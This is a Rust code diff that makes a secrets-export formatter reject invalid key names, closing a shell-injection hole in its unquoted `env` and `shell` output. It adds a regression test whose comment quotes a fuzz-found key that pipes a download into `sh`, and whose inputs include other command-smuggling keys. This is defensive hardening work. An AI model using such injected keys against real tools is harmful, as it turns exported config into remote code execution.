@@ -38,6 +38,8 @@ use std::collections::BTreeMap;
 use std::fmt::{self, Write as _};
 use std::str::FromStr;
 
+use crate::keyname;
+
 /// Why a secret set could not be rendered.
 #[derive(Debug, Clone, PartialEq, Eq, thiserror::Error)]
 #[non_exhaustive]
@@ -55,6 +57,18 @@ pub enum FormatError {
         code: u32,
         /// The format that rejected it.
         format: &'static str,
+    },
+    /// A key was not a valid key name. The server enforces the same grammar,
+    /// so a key outside it means the export did not come from a server
+    /// keeping its contract. The key is shown escaped, so a control character
+    /// in it reaches the terminal as text.
+    #[error(
+        "the export holds the key {key:?}, which is not a valid key name; \
+         refusing to write any of it"
+    )]
+    InvalidKey {
+        /// The key, escaped by `Debug` when displayed.
+        key: String,
     },
     /// The requested format name was not recognised.
     #[error("unknown output format `{0}`")]
@@ -115,15 +129,26 @@ impl FromStr for OutputFormat {
 ///
 /// The result always ends with a newline.
 ///
+/// Every key must pass [`keyname::validate`], in every format. The `env` and
+/// `shell` formats write a key unquoted -- it is part of the syntax the
+/// consumer parses or executes -- and the keys arrive from the server, so a key
+/// outside the grammar is refused here rather than trusted to be harmless. The
+/// quoted formats refuse it too, so that no format is a way round the check.
+///
 /// # Errors
 ///
-/// Returns [`FormatError::UnrepresentableControl`] if a value cannot be encoded
-/// in the target format. Nothing is written in that case -- a partial file is
+/// Returns [`FormatError::InvalidKey`] for a key that is not a valid key name,
+/// and [`FormatError::UnrepresentableControl`] if a value cannot be encoded in
+/// the target format. Nothing is written in either case -- a partial file is
 /// worse than no file.
 pub fn render(
     format: OutputFormat,
     secrets: &BTreeMap<String, String>,
 ) -> Result<String, FormatError> {
+    if let Some(key) = secrets.keys().find(|key| keyname::validate(key).is_err()) {
+        return Err(FormatError::InvalidKey { key: key.clone() });
+    }
+
     match format {
         OutputFormat::Json => Ok(render_json(secrets)),
         OutputFormat::Shell => {
@@ -154,6 +179,9 @@ fn join_lines(lines: impl Iterator<Item = String>) -> String {
 }
 
 /// Renders one `KEY="value"` line for a `.env` file.
+///
+/// The key is written as given, unquoted; [`render`] checks every key against
+/// [`keyname::validate`] before it calls this.
 ///
 /// # Errors
 ///
@@ -188,8 +216,10 @@ pub fn env_line(key: &str, value: &str) -> Result<String, FormatError> {
 
 /// Renders one `export KEY='value'` line.
 ///
-/// Total for any input: single quotes suppress every shell metacharacter, and
-/// an embedded `'` is emitted as `'\''` -- close, escaped quote, reopen.
+/// Total for any value: single quotes suppress every shell metacharacter, and
+/// an embedded `'` is emitted as `'\''` -- close, escaped quote, reopen. The
+/// key is written as given, unquoted; [`render`] checks every key against
+/// [`keyname::validate`] before it calls this.
 pub fn shell_line(key: &str, value: &str) -> String {
     format!("export {key}={}", single_quote(value))
 }
@@ -494,6 +524,24 @@ mod tests {
             "toml".parse::<OutputFormat>(),
             Err(FormatError::UnknownFormat("toml".to_owned()))
         );
+    }
+
+    #[test]
+    fn render_refuses_a_key_that_is_not_a_key_name() {
+        // Found by fuzzing `render`. Keys come from the server, and
+        // `env` and `shell` write them unquoted, so a key such as
+        // `A;curl x|sh;B` became a command in `eval "$(prk secrets download
+        // --format shell)"`. Every format refuses, so no format is the one a
+        // hostile server can reach through.
+        for key in ["", "A B", "A;id;B", "A\nLD_PRELOAD", "1A", "A=B", "A'B"] {
+            let secrets = map(&[(key, "v"), ("FINE", "v")]);
+            for format in OutputFormat::ALL {
+                assert!(
+                    matches!(render(format, &secrets), Err(FormatError::InvalidKey { .. })),
+                    "{format} rendered the key {key:?}"
+                );
+            }
+        }
     }
 
     #[test]
